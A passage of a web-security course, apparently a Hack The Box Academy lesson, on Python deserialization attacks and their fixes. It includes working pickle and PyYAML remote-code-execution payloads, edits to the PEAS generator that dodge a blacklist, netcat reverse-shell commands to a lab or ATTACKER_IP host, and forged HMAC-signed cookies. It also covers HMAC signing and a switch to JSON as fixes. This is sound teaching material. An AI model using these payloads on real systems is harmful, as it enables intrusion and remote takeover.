+<span class="hljs-keyword">import</span> subprocess
+
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">RCE</span>():
+  <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+    <span class="hljs-keyword">return</span> subprocess.<span class="hljs-title function_ invoke__">Popen</span>([<span class="hljs-string">"head"</span>, <span class="hljs-string">"/etc/passwd"</span>])
+
+<span class="hljs-comment"># Serialize (Create the payload)</span>
+exploit = yaml.<span class="hljs-title function_ invoke__">dump</span>(RCE())
+<span class="hljs-built_in">print</span>(exploit)
+
+<span class="hljs-comment"># Deserialize (vulnerable code)</span>
+yaml.<span class="hljs-title function_ invoke__">load</span>(exploit)
+</code></pre></div><p>Running the example script will demonstrate command execution. There is a long error message. However, the command is still run, so our goal is met.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 yaml-example.py 
+
+Traceback (most recent call last):
+  File "/home/kali/Pen/htb/academy/work/Introduction-to-Deserialization-Attacks/3-Exploiting-Python-Deserialization/yaml-example.py", line 11, in &lt;module&gt;
+    exploit = yaml.dump(RCE())
+  File "/home/kali/.local/lib/python3.10/site-packages/yaml/__init__.py", line 290, in dump
+    return dump_all([data], stream, Dumper=Dumper, **kwds)
+  File "/home/kali/.local/lib/python3.10/site-packages/yaml/__init__.py", line 278, in dump_all
+    dumper.represent(data)
+  File "/home/kali/.local/lib/python3.10/site-packages/yaml/representer.py", line 27, in represent
+    node = self.represent_data(data)
+  File "/home/kali/.local/lib/python3.10/site-packages/yaml/representer.py", line 52, in represent_data
+    node = self.yaml_multi_representers[data_type](self, data)
+  File "/home/kali/.local/lib/python3.10/site-packages/yaml/representer.py", line 322, in represent_object
+    reduce = (list(reduce)+[None]*5)[:5]
+TypeError: 'Popen' object is not iterable
+root:x:0:0:root:/root:/usr/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+</code></pre></div><p>For further information, I recommend checking out the following links:</p>
+<ul>
+<li><a href="https://net-square.com/yaml-deserialization-attack-in-python.html" target="_blank" rel="noopener noreferrer">https://net-square.com/yaml-deserialization-attack-in-python.html</a></li>
+<li><a href="https://www.exploit-db.com/docs/english/47655-yaml-deserialization-attack-in-python.pdf" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com/docs/english/47655-yaml-deserialization-attack-in-python.pdf</a></li>
+</ul>
+<hr>
+<h2 id="section-11-h2-4" class="anchored">PEAS</h2>
+<p><a href="https://github.com/j0lt-github/python-deserialization-attack-payload-generator" target="_blank" rel="noopener noreferrer">PEAS</a> is a multi-tool which can generate Python deserialization payloads for <code>Pickle</code>, <code>JSONPickle</code>, <code>PyYAML</code> and <code>ruamel.yaml</code>. I will demonstrate its use against <code>HTBook GmbH &amp; Co KG's</code> website from the previous sections.</p>
+<p>Installation is straightforward; just clone the repository from Github...</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/j0lt-github/python-deserialization-attack-payload-generator.git
+
+Cloning into 'python-deserialization-attack-payload-generator'...
+remote: Enumerating objects: 97, done.
+remote: Counting objects: 100% (3/3), done.
+remote: Compressing objects: 100% (2/2), done.
+remote: Total 97 (delta 0), reused 0 (delta 0), pack-reused 94
+Receiving objects: 100% (97/97), 35.46 KiB | 2.36 MiB/s, done.
+Resolving deltas: 100% (49/49), done.
+</code></pre></div><p>... and install the Python requirements with pip:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cd python-deserialization-attack-payload-generator/
+pip3 install -r requirements.txt 
+
+Defaulting to user installation because normal site-packages is not writeable
+Collecting jsonpickle==1.2
+  Downloading jsonpickle-1.2-py2.py3-none-any.whl (32 kB)
+Collecting PyYAML==5.1.2
+...
+</code></pre></div><p>We can generate a payload for <code>Pickle</code> using the command we used in the previous section to bypass the blacklist filter in place like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 peas.py 
+
+Enter RCE command :n''c -nv 172.17.0.1 9999 -e /bin/s''h
+Enter operating system of target [linux/windows] . Default is linux :linux
+Want to base64 encode payload ? [N/y] :
+Enter File location and name to save :/tmp/payload                                                                                                                                           
+Select Module (Pickle, PyYAML, jsonpickle, ruamel.yaml, All) :pickle
+Done Saving file !!!!
+</code></pre></div><p>Unfortunately, starting a Netcat listener and updating the cookie's value does not result in a reverse shell as expected, but rather an <code>Internal Server Error</code>.</p>
+<p><img class="md-image" src="../../assets/media/c7/c78fc6c62207eaaa.webp" alt="Internal Server Error message indicating the server encountered an error and couldn't complete the request. Possible server overload or application error." width="1107" height="216" loading="lazy" decoding="async" data-full="../../assets/media/c7/c78fc6c62207eaaa.webp" data-caption="Internal Server Error message indicating the server encountered an error and couldn't complete the request. Possible server overload or application error."></p>
+<p>Let's investigate why this is. If we decode the payload, we can see the strings <code>subprocess</code> and <code>Popen</code>, both of which we know are blocked by the blacklist filter in <code>util/auth.py</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat payload_pick | base64 -d
+
+j
+subprocessPopenpython-cX8exec(ch...SNIP...(41))R.
+</code></pre></div><p>Taking a look at the source code for <code>peas.py</code> we see that <code>subprocess.Popen</code> is indeed in use here.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">Gen</span>(<span class="hljs-title class_ inherited__">object</span>):
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__init__</span>(<span class="hljs-params">self, payload</span>):
+        <span class="hljs-variable language_">self</span>.<span class="hljs-property">payload</span> = payload
+
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> subprocess.<span class="hljs-property">Popen</span>, (<span class="hljs-variable language_">self</span>.<span class="hljs-property">payload</span>,)
+...
+</code></pre></div><p>At this point, we see we would need to make a couple of modifications to this tool for it to actually work (in this scenario). Alternatively, we could create a custom payload using our knowledge, but for the sake of this example, I will walk through how to get <code>peas.py</code> working. Inside <code>peas.py</code> you need to make the following changes:</p>
+<ul>
+<li>Swap <code>subprocess.Popen</code> out for <code>os.system</code></li>
+<li>Modify the argument generation as <code>os.system</code> accepts a string instead of an array like <code>subproces.Popen</code></li>
+</ul>
+<p>It should look like this:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#import subprocess</span>
+<span class="hljs-keyword">import</span> os
+...
+        <span class="hljs-comment">#return subprocess.Popen, (self.payload,)</span>
+        <span class="hljs-keyword">return</span> (os.<span class="hljs-property">system</span>, (<span class="hljs-variable language_">self</span>.<span class="hljs-property">payload</span>,))
+...
+        <span class="hljs-comment">#self.payload = pickle.dumps(Gen(tuple(self.case().split(" "))))</span>
+        <span class="hljs-variable language_">self</span>.<span class="hljs-property">payload</span> = pickle.<span class="hljs-title function_ invoke__">dumps</span>(Gen(<span class="hljs-variable language_">self</span>.<span class="hljs-title function_ invoke__">case</span>()))
+...
+            <span class="hljs-comment">#cmd = self.prefix+"python -c exec({})".format(self.chr_encode("__import__('os').system"</span>
+            cmd = <span class="hljs-variable language_">self</span>.<span class="hljs-property">prefix</span>+<span class="hljs-string">"python3 -c 'exec({})'"</span>.<span class="hljs-title function_ invoke__">format</span>(<span class="hljs-variable language_">self</span>.<span class="hljs-title function_ invoke__">chr_encode</span>(<span class="hljs-string">"__import__('os').system"</span>
+...
+</code></pre></div><p>We can try generating the payload again with the modified version of <code>peas.py</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 peas.py 
+
+Enter RCE command :n''c -nv 172.17.0.1 9999 -e /bin/s''h
+Enter operating system of target [linux/windows] . Default is linux :
+Want to base64 encode payload ? [N/y] :y
+Enter File location and name to save :/tmp/payload
+Select Module (Pickle, PyYAML, jsonpickle, ruamel.yaml, All) :pickle
+Done Saving file !!!!
+</code></pre></div><p>You may notice that the generated payload is much longer than the one we created ourselves. This is (mainly) because <code>peas.py</code> encodes strings with <code>chr()</code> so they end up looking like <code>chr(61) + chr(62) + chr(60) + ...</code>. Anyways, starting a local Netcat listener and pasting the cookie value in should now work and give us a reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.92 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 172.17.0.2.
+Ncat: Connection from 172.17.0.2:39385.
+ls -l
+total 56
+-rw-r--r--    1 root     root           184 Oct 11 12:55 Dockerfile
+drwxr-xr-x    1 root     root          4096 Oct 11 18:18 __pycache__
+-rw-r--r--    1 root     root          2038 Oct 11 12:57 app.py
+-rw-r--r--    1 root     root            37 Oct 10 16:51 flag.txt
+-rw-r--r--    1 root     root         20480 Oct 11 18:18 htbooks.sqlite3
+-rw-r--r--    1 root     root            27 Oct 11 12:59 requirements.txt
+drwxr-xr-x    4 root     root          4096 Oct 10 16:51 static
+drwxr-xr-x    2 root     root          4096 Oct 10 16:51 templates
+drwxr-xr-x    1 root     root          4096 Oct 10 16:51 util
+</code></pre></div></div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Patching Deserialization Vulnerabilities<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Download the source code for HTBooks and follow along to this section on your own machine. Install all dependencies with <code>apt install sqlite3 python3-pip</code> then <code>pip3 install -r requirements.txt</code> and finally start the server with <code>python3 -m flask run</code></p>
+    </div>
+</div>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">Introduction to HMACs</h2>
+<p>Ideally, we should never deserialize user-controlled data, but let's imagine we have to. One simple but effective way to patch deserialization vulnerabilities, in that case, is implementing the use of HMACs.</p>
+<p><a href="https://www.rfc-editor.org/rfc/rfc2104" target="_blank" rel="noopener noreferrer">HMAC</a> (Keyed-Hash Message Authentication Code) is a concept from cryptography that can be used to verify the authenticity of a message which must be sent through an untrusted medium. In the case of <code>HTBooks</code>, the <code>message</code> is our serialized <code>Session</code> cookie, and it is untrusted because it is under the user's control between the time the server sends it out and receives it again.</p>
+<p>To put it simply, the server will first generate a checksum using some hash function, let's say <code>SHA1</code> and a <code>secret key</code>. Then, when the server sends out the serialized <code>Session</code> cookie, it will include the generated checksum. When the server receives a <code>Session</code> cookie and checksum, and it wants to check if it was generated by the server or not, it can generate the <code>expected</code> checksum using its <code>secret key</code> and see whether the provided checksum matches or not.</p>
+<hr>
+<h2 id="section-12-h2-2" class="anchored">Patching HTBooks</h2>
+<p>As an example, we will walk through patching <code>HTBooks</code>.</p>
+<p>First, we will define a <code>secret key</code> in <code>util/config.py</code>. We will use this to sign the HMACs we generate.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+SECRET_KEY = <span class="hljs-string">"99308b5cf8de84fe5573a1a775406423"</span>
+</code></pre></div><p>Next, we will make some modifications to <code>util/auth.py</code>, specifically the <code>sessionToCookie</code> and <code>cookieToSession</code> functions. We create and append an HMAC when creating the cookie in <code>sessionToCookie</code>. We verify that this HMAC matches the expected value before unpickling any data in <code>cookieToSession</code>, as was explained above.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-keyword">import</span> hmac
+<span class="hljs-keyword">import</span> hashlib
+...
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">sessionToCookie</span>(<span class="hljs-params">session</span>):
+    <span class="hljs-comment"># Create a pickled object and then calculate an HMAC using our secret key</span>
+    pickled = pickle.<span class="hljs-title function_ invoke__">dumps</span>(session)
+    hmac_calculated = hmac.<span class="hljs-title function_ invoke__">new</span>(config.<span class="hljs-property">SECRET_KEY</span>.<span class="hljs-title function_ invoke__">encode</span>(), pickled, hashlib.<span class="hljs-property">sha512</span>).<span class="hljs-title function_ invoke__">digest</span>()
+
+    <span class="hljs-comment"># Concat the two parts together (base64-encoded) and use it as our cookie</span>
+    cookie = base64.<span class="hljs-title function_ invoke__">b64encode</span>(pickled) + <span class="hljs-string">b'.'</span> + base64.<span class="hljs-title function_ invoke__">b64encode</span>(hmac_calculated)
+    <span class="hljs-keyword">return</span> cookie
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">cookieToSession</span>(<span class="hljs-params">cookie</span>):
+    <span class="hljs-comment"># Split and decode the cookie into Pickle and HMAC</span>
+    pickled_b64, hmac_given_b64 = cookie.<span class="hljs-title function_ invoke__">split</span>(<span class="hljs-string">"."</span>)
+    pickled = base64.<span class="hljs-title function_ invoke__">b64decode</span>(pickled_b64)
+    hmac_given = base64.<span class="hljs-title function_ invoke__">b64decode</span>(hmac_given_b64)
+
+    <span class="hljs-comment"># Calculate the expected HMAC value and check if it matches</span>
+    hmac_expected = hmac.<span class="hljs-title function_ invoke__">new</span>(config.<span class="hljs-property">SECRET_KEY</span>.<span class="hljs-title function_ invoke__">encode</span>(), pickled, hashlib.<span class="hljs-property">sha512</span>).<span class="hljs-title function_ invoke__">digest</span>()
+    <span class="hljs-keyword">if</span> hmac_expected != hmac_given:
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">None</span>
+    
+    <span class="hljs-comment"># We have verified that this server created the cookie, and</span>
+    <span class="hljs-comment"># can now unpickle the object safely</span>
+    unpickled = pickle.<span class="hljs-title function_ invoke__">loads</span>(pickled)
+    <span class="hljs-keyword">return</span> unpickled
+...
+</code></pre></div><p>Running the server and logging in, we can see the new cookie that <code>HTBooks</code> generates. It comes in the format <code>base64(pickle(Session)).base64(hmac)</code>:</p>
+<p><img class="md-image" src="../../assets/media/ed/ed79250de858e3c2.webp" alt="HTBooks page with user logged in as admin. Console shows a warning about layout and displays a document.cookie value. Navigation includes Home, Catalog, More, and Log out." width="1297" height="529" loading="lazy" decoding="async" data-full="../../assets/media/ed/ed79250de858e3c2.webp" data-caption="HTBooks page with user logged in as admin. Console shows a warning about layout and displays a document.cookie value. Navigation includes Home, Catalog, More, and Log out."></p>
+<p>Changing any byte of the pickled data or the HMAC results in the authenticity check failing and the cookie not being deserialized (since it can not be trusted).</p>
+<p>While this update does prevent the attack from before, if we were somehow able to read files from the server and read the contents of <code>util/auth.py</code> and <code>util/config.py</code> we could carry out the same attacks, just with the extra step of calculating the HMAC.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note that this is a hypothetical scenario that requires an extra vulnerability in the system to exist (arbitrary file read), so this is not to say that HMACs are insecure.</p>
+    </div>
+</div>
+<p>Assuming <code>HTBooks</code> implemented this HMAC verification, and we were able to read the contents of <code>util/config.py</code> and <code>util/auth.py</code>, let's quickly walk through obtaining RCE. First, set up the folder structure as before:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tree exploit
+exploit
+├── exploit.py
+└── util
+    └── config.py
+</code></pre></div><p>Next, copy <code>util/config.py</code> from <code>HTBooks</code> into our exploit <code>util/config.py</code>:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># HTBooks GmbH &amp; Co. KG</span>
+<span class="hljs-comment"># 10.10.2022</span>
+
+DB_NAME = <span class="hljs-string">"htbooks.sqlite3"</span>
+AUTH_COOKIE_NAME = <span class="hljs-string">"auth_8bH3mjF6n9"</span>
+SECRET_KEY = <span class="hljs-string">"99308b5cf8de84fe5573a1a775406423"</span>
+</code></pre></div><p>Finally, we just need to modify our <code>exploit.py</code> from the RCE section to generate the corresponding HMAC value:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> pickle
+<span class="hljs-keyword">import</span> base64
+<span class="hljs-keyword">import</span> hashlib
+<span class="hljs-keyword">import</span> hmac
+<span class="hljs-keyword">import</span> os
+<span class="hljs-keyword">import</span> util.config
+
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">RCE</span>:
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> os.<span class="hljs-property">system</span>, (<span class="hljs-string">"nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/sh"</span>,)
+
+r = RCE()
+p = pickle.<span class="hljs-title function_ invoke__">dumps</span>(r)
+h = hmac.<span class="hljs-title function_ invoke__">new</span>(util.<span class="hljs-property">config</span>.<span class="hljs-property">SECRET_KEY</span>.<span class="hljs-title function_ invoke__">encode</span>(), p, hashlib.<span class="hljs-property">sha512</span>).<span class="hljs-title function_ invoke__">digest</span>()
+c = base64.<span class="hljs-title function_ invoke__">b64encode</span>(p) + <span class="hljs-string">b'.'</span> + base64.<span class="hljs-title function_ invoke__">b64encode</span>(h)
+<span class="hljs-built_in">print</span>(c.<span class="hljs-title function_ invoke__">decode</span>())
+</code></pre></div><p>Running the updated exploit code will give us a longer payload (since it includes an HMAC at the end).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 exploit.py 
+
+gASVPAAAAAAAAACMBXBvc2l...SNIP...5IC1lIC9iaW4vc2iUhZRSlC4=.jlPg/hUsa4aLr0SpFq06Xya0i8IJzyh6ELt...SNIP...I5CyQa2yejlPNX5Tg==
+</code></pre></div><p>We can start a local Netcat listener, paste the cookie value in and receive a reverse shell as in the previous section.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.93 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 192.168.43.164.
+Ncat: Connection from 192.168.43.164:37992.
+ls -l
+total 52
+-rw-r--r-- 1 kali kali  2037 Oct 12 06:21 app.py
+-rw-r--r-- 1 kali kali   184 Oct 12 06:17 Dockerfile
+-rw-r--r-- 1 kali kali    15 Oct 12 06:18 flag.txt
+-rw-r--r-- 1 kali kali 20480 Oct 12 08:02 htbooks.sqlite3
+drwxr-xr-x 2 kali kali  4096 Oct 12 06:21 __pycache__
+-rw-r--r-- 1 kali kali    27 Oct 12 06:17 requirements.txt
+drwxr-xr-x 4 kali kali  4096 Oct 12 06:17 static
+drwxr-xr-x 2 kali kali  4096 Oct 12 06:17 templates
+drwxr-xr-x 3 kali kali  4096 Oct 12 06:21 util
+</code></pre></div></div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Avoiding Deserialization Vulnerabilities<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">To follow along with this section, SSH into the target with the credentials you found in <code>/var/www/htbank/creds.txt</code>. Both <code>Vim</code> and <code>Nano</code> are installed on the machine.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-13-h2-1" class="anchored">Introduction to Safe Data Formats</h2>
+<p>In the previous section, we patched the deserialization vulnerability using HMACs. However, we continued to demonstrate that, combined with an LFI vulnerability or some other way to read files on the server, we would still be able to get remote code execution.</p>
+<p>In both Python and PHP, we've seen how deserialization vulnerabilities occur when <code>unserialize</code>, <code>pickle.loads</code>, <code>yaml.load</code>, or a similar function is called. If we were to instead use a safer data format such as JSON or XML and altogether avoid the use of a deserialization function, then these problems should theoretically be avoided.</p>
+<p>Since we walked through <code>HTBooks</code> (Python) in the previous section, we will walk through updating <code>HTBank</code> (PHP) in this section to use JSON and avoid deserialization vulnerabilities altogether. We also know that <code>HTBank</code> suffers from XSS, command injection, and arbitrary file uploads, which merely switching to JSON format will not solve, so we will need to address these as well.</p>
+<hr>
+<h2 id="section-13-h2-2" class="anchored">Updating HTBank</h2>
+<p>As a first step, we can delete <code>app/Helpers/UserSettings.php</code> since we will not need the class to generate and read JSON objects.</p>
+<p>Next, we will make a couple of changes to <code>app/Http/Controlls/HTController.php</code>. When handling exports, instead of creating a <code>UserSettings</code> object and serializing it, we will create an array of <code>key =&gt; value</code> pairs containing the same information and then convert this to JSON format using <code>json_encode</code>. Regarding imports, we will decode the JSON object with <code>json_decode</code> and then update the user object with the values rather than deserializing a <code>UserSettings</code> object and updating from that. In addition to those changes, we will need to recreate the functionality (originally in <code>app/Helpers/UserSettings.php</code>), which logged serialization and deserialization events to <code>/tmp/htbank.log</code>. Rather than using <code>shell_exec</code>, which could lead to the same command injection vulnerability if we were not careful, we can use native PHP functions to write to the file in append mode.</p>
+<p>Altogether, the new code should look like this (the old code is commented out so you may see the difference):</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">handleSettingsIE</span>(<span class="hljs-params">Request <span class="hljs-variable">$request</span></span>) </span>{
+        <span class="hljs-keyword">if</span> (<span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">check</span>()) {
+            <span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'export'</span>])) {
+                <span class="hljs-variable">$user</span> = <span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">user</span>();
+
+                <span class="hljs-comment">// $userSettings = new UserSettings($user-&gt;name, $user-&gt;email, $user-&gt;password, $user-&gt;profile_pic);</span>
+                <span class="hljs-comment">// $exportedSettings = base64_encode(serialize($userSettings));</span>
+                <span class="hljs-variable">$userSettings</span> = <span class="hljs-keyword">array</span>(<span class="hljs-string">"name"</span> =&gt; <span class="hljs-variable">$user</span>-&gt;name, <span class="hljs-string">"email"</span> =&gt; <span class="hljs-variable">$user</span>-&gt;email, <span class="hljs-string">"password"</span> =&gt; <span class="hljs-variable">$user</span>-&gt;password, <span class="hljs-string">"profile_pic"</span> =&gt; <span class="hljs-variable">$user</span>-&gt;profile_pic);
+                <span class="hljs-variable">$exportedSettings</span> = <span class="hljs-title function_ invoke__">base64_encode</span>(<span class="hljs-title function_ invoke__">json_encode</span>(<span class="hljs-variable">$userSettings</span>));
+
+                <span class="hljs-comment">// [UserSettings.__wakeup()]</span>
+                <span class="hljs-comment">// shell_exec('echo "$(date +\'[%d.%m.%Y %H:%M:%S]\') Unserialized user \'' . $this-&gt;getName() . '\'" &gt;&gt; /tmp/htbank.log');</span>
+                <span class="hljs-variable">$fp</span> = <span class="hljs-title function_ invoke__">fopen</span>(<span class="hljs-string">"/tmp/htbank.log"</span>, <span class="hljs-string">"a"</span>);
+                <span class="hljs-title function_ invoke__">fwrite</span>(<span class="hljs-variable">$fp</span>, <span class="hljs-title function_ invoke__">date</span>(<span class="hljs-string">"[d.m.Y H:i:s]"</span>) . <span class="hljs-string">" Serialized user '"</span> . <span class="hljs-variable">$user</span>-&gt;name . <span class="hljs-string">"'\n"</span>);
+                <span class="hljs-title function_ invoke__">fclose</span>(<span class="hljs-variable">$fp</span>);
+
+                <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-message'</span>, <span class="hljs-string">'Exported user settings!'</span>);
+                <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-exported-settings'</span>, <span class="hljs-variable">$exportedSettings</span>);
+            } 
+            <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'import'</span>]) &amp;&amp; !<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'settings'</span>])) {
+                <span class="hljs-comment">// $userSettings = unserialize(base64_decode($request['settings']));</span>
+                <span class="hljs-comment">// $user = Auth::user();</span>
+                <span class="hljs-comment">// $user-&gt;name = $userSettings-&gt;getName();</span>
+                <span class="hljs-comment">// $user-&gt;email = $userSettings-&gt;getEmail();</span>
+                <span class="hljs-comment">// $user-&gt;password = $userSettings-&gt;getPassword();</span>
+                <span class="hljs-comment">// $user-&gt;profile_pic = $userSettings-&gt;getProfilePic();</span>
+                <span class="hljs-comment">// $user-&gt;save();</span>
+                <span class="hljs-variable">$userSettings</span> = <span class="hljs-title function_ invoke__">json_decode</span>(<span class="hljs-title function_ invoke__">base64_decode</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'settings'</span>]));
+                <span class="hljs-variable">$user</span> = <span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">user</span>();
+                <span class="hljs-variable">$user</span>-&gt;name = <span class="hljs-variable">$userSettings</span>-&gt;name;
+                <span class="hljs-variable">$user</span>-&gt;email = <span class="hljs-variable">$userSettings</span>-&gt;email;
+                <span class="hljs-variable">$user</span>-&gt;password = <span class="hljs-variable">$userSettings</span>-&gt;password;
+                <span class="hljs-variable">$user</span>-&gt;profile_pic = <span class="hljs-variable">$userSettings</span>-&gt;profile_pic;
+                <span class="hljs-variable">$user</span>-&gt;<span class="hljs-title function_ invoke__">save</span>();
+
+                <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-message'</span>, <span class="hljs-string">"Imported settings for '"</span> . <span class="hljs-variable">$userSettings</span>-&gt;name . <span class="hljs-string">"'"</span>);
+            }
+            <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">back</span>();
+        }
+        <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">redirect</span>(<span class="hljs-string">"/login"</span>)-&gt;<span class="hljs-title function_ invoke__">withSuccess</span>(<span class="hljs-string">'You must be logged in to complete this action'</span>);
+    }
+...
+</code></pre></div><p>Next, we will add a validation step in the file upload so that only images can be uploaded (in <code>app/Http/Controllers/HTController.php::handleSettings()</code>):</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">"profile_pic"</span>])) {
+        <span class="hljs-variable">$request</span>-&gt;<span class="hljs-title function_ invoke__">validate</span>([<span class="hljs-string">'profile_pic'</span> =&gt; <span class="hljs-string">'required|image'</span>]);
+        <span class="hljs-variable">$file</span> = <span class="hljs-variable">$request</span>-&gt;<span class="hljs-title function_ invoke__">file</span>(<span class="hljs-string">'profile_pic'</span>);
+        <span class="hljs-variable">$fname</span> = <span class="hljs-title function_ invoke__">md5</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">20</span>));
+        <span class="hljs-variable">$file</span>-&gt;<span class="hljs-title function_ invoke__">move</span>(<span class="hljs-string">'uploads'</span>,<span class="hljs-string">"<span class="hljs-subst">$fname</span>.jpg"</span>);
+        <span class="hljs-variable">$user</span>-&gt;profile_pic = <span class="hljs-string">"uploads/<span class="hljs-subst">$fname</span>.jpg"</span>;
+    }
+...
+</code></pre></div><p>Although "unnecessary", it's nice to update <code>settings.blade.php</code> so that the end-user receives an error message if the profile picture fails validation.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    &lt;div <span class="hljs-class"><span class="hljs-keyword">class</span>="<span class="hljs-title">form</span>-<span class="hljs-title">group</span> <span class="hljs-title">mb</span>-3"&gt;
+        &lt;<span class="hljs-title">label</span> <span class="hljs-title">for</span>="<span class="hljs-title">ppic</span>"&gt;<span class="hljs-title">Update</span> <span class="hljs-title">profile</span> <span class="hljs-title">picture</span> (<span class="hljs-title">Only</span> <span class="hljs-title">JPG</span>)&lt;/<span class="hljs-title">label</span>&gt;
